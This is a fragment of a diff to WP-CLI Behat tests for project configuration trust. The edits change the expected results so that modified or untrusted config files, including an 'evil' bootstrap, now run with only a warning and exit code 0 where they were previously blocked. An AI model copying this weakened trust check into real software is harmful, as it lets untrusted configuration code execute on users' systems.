               $changed = WP_CLI::runcommand( 'cli version', array( 'return' => 'all', 'exit_error' => false ) );
               WP_CLI::log( 'Changed code: ' . $changed->return_code );
@@ -2891,13 +3151,21 @@ Feature: Have a config file
       """
     And STDOUT should contain:
       """
-      Changed code: 1
+      Nested stderr: []
+      """
+    And STDOUT should contain:
+      """
+      Changed code: 0
+      """
+    And STDOUT should contain:
+      """
+      Warning: Project configuration file
       """
     And STDOUT should contain:
       """
       has been modified since it was trusted
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       Changed stdout: CHANGED_AFTER_APPROVAL
       """
@@ -2939,13 +3207,13 @@ Feature: Have a config file
     When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version` from 'evil'
     Then STDERR should contain:
       """
-      Untrusted project configuration file
+      Warning: Untrusted project configuration file
       """
-    And STDOUT should not contain:
+    And STDOUT should contain:
       """
       EVIL_BOOTSTRAP
       """
-    And the return code should be 1
+    And the return code should be 0
 
   @skip-windows @skip-macos
   Scenario: System config outside open_basedir is skipped without a warning
